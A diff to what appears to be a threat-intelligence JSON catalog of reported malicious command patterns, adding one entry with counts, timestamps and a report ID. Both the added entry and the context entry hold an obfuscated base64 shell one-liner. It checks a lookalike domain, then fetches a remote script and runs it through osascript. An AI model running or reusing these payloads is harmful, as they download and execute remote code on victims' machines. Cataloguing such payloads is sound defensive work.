@@ -540,6 +540,19 @@
     ]
   },
   {
+    "Pattern": "_db94=fd3959f24c07;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC82ODZiYzlhMWRjMWNhZDllZDJkNDhkODY1ZTgwM2U5YWFiNWJhYTEwMTZjZmMwMmIyMWE2OGVlOThiMjI1NmZkJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-08T22:05:50.476000+00:00",
+    "LastSeen": "2026-12-08T22:05:50.476000+00:00",
+    "ReportIds": [
+      "cmxf90b10013j0omlno603ha6"
+    ],
+    "PayloadExamples": [
+      "_db94=fd3959f24c07;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC82ODZiYzlhMWRjMWNhZDllZDJkNDhkODY1ZTgwM2U5YWFiNWJhYTEwMTZjZmMwMmIyMWE2OGVlOThiMjI1NmZkJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
+    ]
+  },
+  {
     "Pattern": "_e6bb=f37ffc;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC80NGYzNTNhNzc3ZmU1YWM0OTUxODk0ZDI1ZDFkNjE3OTEyNDEwYmY0ODQxYjJhMDIwMGMyNGEzYmI4NmQ3ZjExJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
